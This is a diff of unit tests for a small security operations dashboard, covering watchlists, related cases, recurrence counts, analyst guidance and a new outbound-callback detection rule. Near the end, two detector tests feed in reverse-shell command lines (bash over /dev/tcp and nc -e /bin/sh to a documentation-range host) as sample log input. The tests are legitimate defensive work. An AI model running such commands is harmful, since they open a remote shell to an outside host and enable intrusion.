@@ -8,7 +8,9 @@ from core import alert as alert_store
 from core import incident
 from core.parser import parse_line
 from dashboard import app as dashboard_app
+from dashboard import analyst_guidance
 from dashboard import mitre_attack
+from dashboard import related_case_relation
 from detection.engine import process_event, reset_state as reset_detectors
 from investigation import correlation
 from investigation.timeline import add_event, get_timeline, reset_state as reset_timeline
@@ -262,6 +264,11 @@ class BackendHardeningTests(unittest.TestCase):
                 "Privilege Escalation",
                 "T1548",
                 "Abuse Elevation Control Mechanism",
+            ),
+            "SUSPICIOUS_OUTBOUND_CALLBACK": (
+                "Command and Control",
+                "T1095",
+                "Non-Application Layer Protocol",
             ),
         }
 
@@ -801,6 +808,63 @@ class BackendHardeningTests(unittest.TestCase):
         self.assertIn(b"MiniSOC Incident Report", pdf_response.data)
         self.assertIn(b"MITRE ATT&CK Technique: T1110 Brute Force", pdf_response.data)
 
+    def test_known_alert_type_renders_analyst_guidance(self):
+        created = incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get(f"/incidents/{created['id']}")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertIn("Recommended Next Actions", html)
+        self.assertIn("Review failed login count, usernames, and source IP reputation.", html)
+        self.assertIn("Confirm whether any successful SSH login followed the failures.", html)
+
+    def test_unknown_alert_type_uses_generic_analyst_guidance(self):
+        self.assertEqual(
+            analyst_guidance("UNMAPPED_ALERT")[0],
+            "Review the alert timeline and raw evidence for trigger context.",
+        )
+        created = incident.update_incident(
+            self.alert("UNMAPPED_ALERT", "MEDIUM"),
+            [{"time": "10:00:00", "event": "unknown"}],
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get(f"/incidents/{created['id']}")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertIn("Recommended Next Actions", html)
+        self.assertIn("Review the alert timeline and raw evidence for trigger context.", html)
+        self.assertIn("Document findings and set disposition before resolving or suppressing.", html)
+
+    def test_incident_detail_still_renders_normal_case_context(self):
+        created = incident.update_incident(
+            self.alert("PORT_SCAN", "MEDIUM", ip="203.0.113.50", user="scanner"),
+            [{"time": "10:00:00", "event": "port_scan"}],
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get(f"/incidents/{created['id']}")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertIn("Case Summary", html)
+        self.assertIn("Watchlist Context", html)
+        self.assertIn("Related Cases", html)
+        self.assertIn("Analyst Notes", html)
+        self.assertIn("PORT_SCAN", html)
+
     def test_dashboard_renders_enriched_mitre_info(self):
         incident.update_incident(
             self.alert("SSH_BRUTE_FORCE", "HIGH"),
@@ -818,12 +882,423 @@ class BackendHardeningTests(unittest.TestCase):
         self.assertIn("<th>MITRE</th>", html)
         self.assertIn("T1110", html)
         self.assertIn("Brute Force", html)
-        self.assertIn('["Case", "Status", "Severity", "Triage", "Disposition", "Owner", "Alert", "MITRE", "User", "IP", "SLA", "Updated"]', html)
+        self.assertIn('["Case", "Status", "Severity", "Triage", "Disposition", "Owner", "Alert", "MITRE", "User", "IP", "Seen", "Watchlist", "SLA", "Updated"]', html)
 
         payload = data_response.get_json()
         self.assertEqual(payload["incidents"][0]["mitre"]["tactic"], "Credential Access")
         self.assertEqual(payload["incidents"][0]["mitre"]["technique_id"], "T1110")
         self.assertEqual(payload["incidents"][0]["mitre"]["technique_name"], "Brute Force")
+
+    def test_first_time_incident_has_zero_recurrence_counts(self):
+        incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get("/dashboard/data")
+
+        recurrence = response.get_json()["incidents"][0]["recurrence"]
+        self.assertEqual(recurrence["previous_ip_cases"], 0)
+        self.assertEqual(recurrence["previous_user_cases"], 0)
+        self.assertFalse(recurrence["seen_before"])
+
+    def test_repeated_ip_and_user_recurrence_counts_exclude_current_case(self):
+        incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH", ip="203.0.113.10", user="analyst"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+        incident.update_incident(
+            self.alert("PORT_SCAN", "HIGH", ip="203.0.113.10", user="operator"),
+            [{"time": "10:01:00", "event": "port_scan"}],
+            success=False,
+            compromise=False,
+        )
+        incident.update_incident(
+            self.alert("SUSPICIOUS_LOGIN_NEW_IP", "MEDIUM", ip="203.0.113.11", user="analyst"),
+            [{"time": "10:02:00", "event": "success_login"}],
+            success=True,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get("/dashboard/data")
+
+        incidents = {
+            item["id"]: item
+            for item in response.get_json()["incidents"]
+        }
+        self.assertEqual(incidents["CASE-000001"]["recurrence"]["previous_ip_cases"], 1)
+        self.assertEqual(incidents["CASE-000001"]["recurrence"]["previous_user_cases"], 1)
+        self.assertTrue(incidents["CASE-000001"]["recurrence"]["seen_before"])
+        self.assertEqual(incidents["CASE-000002"]["recurrence"]["previous_ip_cases"], 1)
+        self.assertEqual(incidents["CASE-000002"]["recurrence"]["previous_user_cases"], 0)
+        self.assertEqual(incidents["CASE-000003"]["recurrence"]["previous_ip_cases"], 0)
+        self.assertEqual(incidents["CASE-000003"]["recurrence"]["previous_user_cases"], 1)
+
+    def test_incident_detail_renders_recurrence_info(self):
+        incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH", ip="203.0.113.10", user="analyst"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+        incident.update_incident(
+            self.alert("PORT_SCAN", "HIGH", ip="203.0.113.10", user="operator"),
+            [{"time": "10:01:00", "event": "port_scan"}],
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get("/incidents/CASE-000002")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertIn("Seen Before", html)
+        self.assertIn("Previous IP Cases", html)
+        self.assertIn("Previous User Cases", html)
+        self.assertIn("<dd>Yes</dd>", html)
+        self.assertIn("<dd>1</dd>", html)
+
+    def test_first_time_incident_has_no_related_cases(self):
+        incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get("/incidents/CASE-000001")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertIn("Related Cases", html)
+        self.assertIn("No related cases found.", html)
+
+    def test_related_case_same_ip_appears(self):
+        incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH", ip="203.0.113.10", user="analyst"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+        incident.update_incident(
+            self.alert("PORT_SCAN", "HIGH", ip="203.0.113.10", user="operator"),
+            [{"time": "10:01:00", "event": "port_scan"}],
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get("/incidents/CASE-000002")
+
+        html = response.get_data(as_text=True)
+        self.assertIn("CASE-000001", html)
+        self.assertIn("SSH_BRUTE_FORCE", html)
+        self.assertIn("Same IP", html)
+
+    def test_related_case_same_user_appears(self):
+        incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH", ip="203.0.113.10", user="analyst"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+        incident.update_incident(
+            self.alert("SUSPICIOUS_LOGIN_NEW_IP", "MEDIUM", ip="203.0.113.11", user="analyst"),
+            [{"time": "10:01:00", "event": "success_login"}],
+            success=True,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get("/incidents/CASE-000002")
+
+        html = response.get_data(as_text=True)
+        self.assertIn("CASE-000001", html)
+        self.assertIn("SSH_BRUTE_FORCE", html)
+        self.assertIn("Same User", html)
+
+    def test_related_case_same_ip_and_user_relation_is_combined(self):
+        relation = related_case_relation(
+            {"ip": "203.0.113.10", "user": "analyst"},
+            {"ip": "203.0.113.10", "user": "analyst"},
+        )
+
+        self.assertEqual(relation, "Same IP + User")
+
+    def test_related_cases_exclude_current_incident(self):
+        first = incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH", ip="203.0.113.10", user="analyst"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+        incident.update_incident(
+            self.alert("HOST_COMPROMISE_CRITICAL", "CRITICAL", ip="203.0.113.10", user="analyst"),
+            [{"time": "10:01:00", "event": "privilege_escalation"}],
+            success=True,
+            compromise=True,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get(f"/incidents/{first['id']}")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(html.count(f">{first['id']}</a>"), 0)
+        self.assertIn("No related cases found.", html)
+
+    def test_incident_detail_renders_related_cases(self):
+        incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH", ip="203.0.113.10", user="analyst"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+        incident.update_incident(
+            self.alert("PORT_SCAN", "HIGH", ip="203.0.113.10", user="operator"),
+            [{"time": "10:01:00", "event": "port_scan"}],
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get("/incidents/CASE-000002")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertIn("Related Cases", html)
+        self.assertIn('href="/incidents/CASE-000001"', html)
+        self.assertIn("SSH_BRUTE_FORCE · HIGH · OPEN", html)
+
+    def test_watchlist_entry_persistence(self):
+        entry = incident.create_watchlist_entry("IP", "203.0.113.10", reason="Known scanner")
+
+        entries = incident.list_watchlist_entries()
+        self.assertEqual(entry["id"], 1)
+        self.assertEqual(entries, [entry])
+        self.assertEqual(entries[0]["type"], "IP")
+        self.assertEqual(entries[0]["value"], "203.0.113.10")
+        self.assertEqual(entries[0]["reason"], "Known scanner")
+        self.assertIn("created_at", entries[0])
+
+    def test_watchlisted_ip_match(self):
+        incident.create_watchlist_entry("IP", "203.0.113.10", reason="Priority source")
+        incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH", ip="203.0.113.10", user="analyst"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get("/dashboard/data")
+
+        watchlist = response.get_json()["incidents"][0]["watchlist"]
+        self.assertTrue(watchlist["is_watchlisted"])
+        self.assertEqual(watchlist["label"], "IP: 203.0.113.10")
+        self.assertEqual(watchlist["matches"][0]["reason"], "Priority source")
+
+    def test_watchlisted_user_match(self):
+        incident.create_watchlist_entry("User", "analyst", reason="Repeated target")
+        incident.update_incident(
+            self.alert("SUSPICIOUS_LOGIN_NEW_IP", "MEDIUM", ip="203.0.113.20", user="analyst"),
+            [{"time": "10:00:00", "event": "success_login"}],
+            success=True,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get("/dashboard/data")
+
+        watchlist = response.get_json()["incidents"][0]["watchlist"]
+        self.assertTrue(watchlist["is_watchlisted"])
+        self.assertEqual(watchlist["label"], "User: analyst")
+        self.assertEqual(watchlist["matches"][0]["reason"], "Repeated target")
+
+    def test_dashboard_renders_watchlist_signal(self):
+        incident.create_watchlist_entry("IP", "203.0.113.10", reason="Priority source")
+        incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH", ip="203.0.113.10", user="analyst"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get("/")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertIn("<th>Watchlist</th>", html)
+        self.assertIn(">IP: 203.0.113.10</td>", html)
+        self.assertIn("incident.watchlist.label", html)
+
+    def test_validation_matrix_page_loads_with_current_detection_scenarios(self):
+        with dashboard_app.test_client() as client:
+            response = client.get("/validation-matrix")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertIn("Attack Validation Matrix", html)
+        self.assertIn("Port scan", html)
+        self.assertIn("SSH brute force", html)
+        self.assertIn("Successful login + privilege escalation", html)
+        self.assertIn("Suspicious outbound callback / reverse shell", html)
+        self.assertIn("Exfiltration simulation", html)
+        self.assertIn("PORT_SCAN", html)
+        self.assertIn("SSH_BRUTE_FORCE", html)
+        self.assertIn("PRIVILEGE_ESCALATION", html)
+        self.assertIn("SUSPICIOUS_OUTBOUND_CALLBACK", html)
+        self.assertIn("POSSIBLE_DATA_EXFILTRATION", html)
+        self.assertIn("<th>Detected</th>", html)
+        self.assertIn("<th>Partial</th>", html)
+        self.assertIn("<th>Missed</th>", html)
+        self.assertIn("<th>Notes</th>", html)
+
+    def test_dashboard_links_to_validation_matrix(self):
+        with dashboard_app.test_client() as client:
+            response = client.get("/")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertIn('href="/validation-matrix"', html)
+        self.assertIn("Validation Matrix", html)
+
+    def test_incident_detail_renders_watchlist_info(self):
+        created = incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH", ip="203.0.113.10", user="analyst"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+        incident.create_watchlist_entry("User", "analyst", reason="VIP account")
+
+        with dashboard_app.test_client() as client:
+            response = client.get(f"/incidents/{created['id']}")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertIn("Watchlist Context", html)
+        self.assertIn("User: analyst", html)
+        self.assertIn("VIP account", html)
+        self.assertIn("Watchlist User", html)
+        self.assertIn("Watchlist IP", html)
+
+    def test_incident_detail_can_create_watchlist_entries(self):
+        created = incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH", ip="203.0.113.10", user="analyst"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.post(
+                f"/incidents/{created['id']}/watchlist",
+                data={"type": "IP", "reason": "Escalate recurring source"},
+                follow_redirects=True,
+            )
+
+        entries = incident.list_watchlist_entries()
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertEqual(entries[0]["type"], "IP")
+        self.assertEqual(entries[0]["value"], "203.0.113.10")
+        self.assertEqual(entries[0]["reason"], "Escalate recurring source")
+        self.assertIn("Escalate recurring source", html)
+
+    def test_watchlist_management_page_loads(self):
+        with dashboard_app.test_client() as client:
+            response = client.get("/watchlist")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertIn("Watchlist Management", html)
+        self.assertIn("No watchlist entries.", html)
+
+    def test_watchlist_management_renders_entries_newest_first(self):
+        first = incident.create_watchlist_entry("IP", "203.0.113.10", reason="Known scanner")
+        second = incident.create_watchlist_entry("User", "analyst", reason="Sensitive account")
+
+        with dashboard_app.test_client() as client:
+            response = client.get("/watchlist")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertIn("<th>ID</th>", html)
+        self.assertIn("<th>Type</th>", html)
+        self.assertIn("<th>Value</th>", html)
+        self.assertIn("<th>Reason</th>", html)
+        self.assertIn("<th>Created</th>", html)
+        self.assertIn(f"<td>{first['id']}</td>", html)
+        self.assertIn("203.0.113.10", html)
+        self.assertIn("Known scanner", html)
+        self.assertIn(f"<td>{second['id']}</td>", html)
+        self.assertIn("analyst", html)
+        self.assertLess(html.index("Sensitive account"), html.index("Known scanner"))
+
+    def test_watchlist_management_can_delete_entry(self):
+        entry = incident.create_watchlist_entry("IP", "203.0.113.10", reason="Known scanner")
+
+        with dashboard_app.test_client() as client:
+            response = client.post(
+                f"/watchlist/{entry['id']}/delete",
+                follow_redirects=True,
+            )
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertEqual(incident.list_watchlist_entries(), [])
+        self.assertIn("No watchlist entries.", html)
+        self.assertNotIn("Known scanner", html)
+
+    def test_deleted_watchlist_entry_no_longer_matches_incidents(self):
+        entry = incident.create_watchlist_entry("IP", "203.0.113.10", reason="Known scanner")
+        incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH", ip="203.0.113.10", user="analyst"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            client.post(f"/watchlist/{entry['id']}/delete")
+            response = client.get("/dashboard/data")
+
+        watchlist = response.get_json()["incidents"][0]["watchlist"]
+        self.assertFalse(watchlist["is_watchlisted"])
+        self.assertEqual(watchlist["label"], "Clear")
+        self.assertEqual(watchlist["matches"], [])
+
+    def test_dashboard_renders_recurrence_signal(self):
+        incident.update_incident(
+            self.alert("SSH_BRUTE_FORCE", "HIGH", ip="203.0.113.10", user="analyst"),
+            [{"time": "10:00:00", "event": "failed_login"}],
+            success=False,
+            compromise=False,
+        )
+        incident.update_incident(
+            self.alert("PORT_SCAN", "HIGH", ip="203.0.113.10", user="operator"),
+            [{"time": "10:01:00", "event": "port_scan"}],
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            response = client.get("/")
+
+        html = response.get_data(as_text=True)
+        self.assertEqual(response.status_code, 200)
+        self.assertIn("<th>Seen</th>", html)
+        self.assertIn(">Repeat</td>", html)
+        self.assertIn('incident.recurrence.seen_before ? "Repeat" : "New"', html)
 
     def test_mitre_templates_do_not_render_duplicate_leftovers(self):
         incident.update_incident(
@@ -839,12 +1314,6 @@ class BackendHardeningTests(unittest.TestCase):
 
         dashboard_html = dashboard_response.get_data(as_text=True)
         detail_html = detail_response.get_data(as_text=True)
-        self.assertEqual(
-            dashboard_html.count(
-                'const headers = ["Case", "Status", "Severity", "Triage", "Disposition", "Owner", "Alert", "MITRE", "User", "IP", "SLA", "Updated"];'
-            ),
-            1,
-        )
         self.assertEqual(detail_html.count("<dt>MITRE Tactic</dt>"), 1)
         self.assertEqual(detail_html.count("<dt>MITRE Technique</dt>"), 1)
         self.assertNotIn("<dt>MITRE</dt>", detail_html)
@@ -1189,7 +1658,7 @@ class BackendHardeningTests(unittest.TestCase):
             1,
         )
         self.assertEqual(
-            html.count('const headers = ["Case", "Status", "Severity", "Triage", "Disposition", "Owner", "Alert", "MITRE", "User", "IP", "SLA", "Updated"];'),
+            html.count('const headers = ["Case", "Status", "Severity", "Triage", "Disposition", "Owner", "Alert", "MITRE", "User", "IP", "Seen", "Watchlist", "SLA", "Updated"];'),
             1,
         )
 
@@ -1239,6 +1708,61 @@ class BackendHardeningTests(unittest.TestCase):
         self.assertEqual(len(correlated), 1)
         self.assertEqual(correlated[0]["type"], "MULTI_STAGE_INTRUSION")
         self.assertEqual(correlated[0]["severity"], "CRITICAL")
+
+    def test_suspicious_outbound_callback_rule_triggers_on_reverse_shell_command(self):
+        event = parse_line(
+            "2026-04-15T23:55:00 bash[1801]: operator: "
+            "COMMAND=bash -i >& /dev/tcp/198.51.100.50/4444 0>&1"
+        )
+
+        alerts = process_event(event)
+
+        self.assertEqual(len(alerts), 1)
+        self.assertEqual(alerts[0]["type"], "SUSPICIOUS_OUTBOUND_CALLBACK")
+        self.assertEqual(alerts[0]["severity"], "HIGH")
+        self.assertEqual(alerts[0]["user"], "operator")
+        self.assertEqual(alerts[0]["indicator"], "shell over /dev/tcp")
+        self.assertIn("/dev/tcp/198.51.100.50/4444", alerts[0]["command"])
+
+    def test_suspicious_outbound_callback_rule_ignores_normal_shell_command(self):
+        event = parse_line(
+            "2026-04-15T23:55:00 bash[1801]: operator: COMMAND=netstat -tulpn"
+        )
+
+        alerts = process_event(event)
+
+        self.assertNotIn(
+            "SUSPICIOUS_OUTBOUND_CALLBACK",
+            [alert["type"] for alert in alerts],
+        )
+
+    def test_suspicious_outbound_callback_incident_flow(self):
+        event = parse_line(
+            "2026-04-15T23:55:00 bash[1801]: operator: "
+            "COMMAND=nc -e /bin/sh 198.51.100.50 4444"
+        )
+        alerts = process_event(event)
+        alert = alerts[0]
+
+        updated = incident.update_incident(
+            alert,
+            timeline_from_alert(alert),
+            success=False,
+            compromise=False,
+        )
+
+        with dashboard_app.test_client() as client:
+            dashboard_response = client.get("/")
+            detail_response = client.get(f"/incidents/{updated['id']}")
+
+        dashboard_html = dashboard_response.get_data(as_text=True)
+        detail_html = detail_response.get_data(as_text=True)
+        self.assertEqual(updated["alert_type"], "SUSPICIOUS_OUTBOUND_CALLBACK")
+        self.assertEqual(updated["severity"], "HIGH")
+        self.assertIn("SUSPICIOUS_OUTBOUND_CALLBACK", dashboard_html)
+        self.assertIn("SUSPICIOUS_OUTBOUND_CALLBACK", detail_html)
+        self.assertIn("Command and Control", detail_html)
+        self.assertIn("T1095", detail_html)
 
     def test_direct_detection_alerts_satisfy_incident_contract(self):
         direct_alerts, _ = self.replay_contract_inputs()
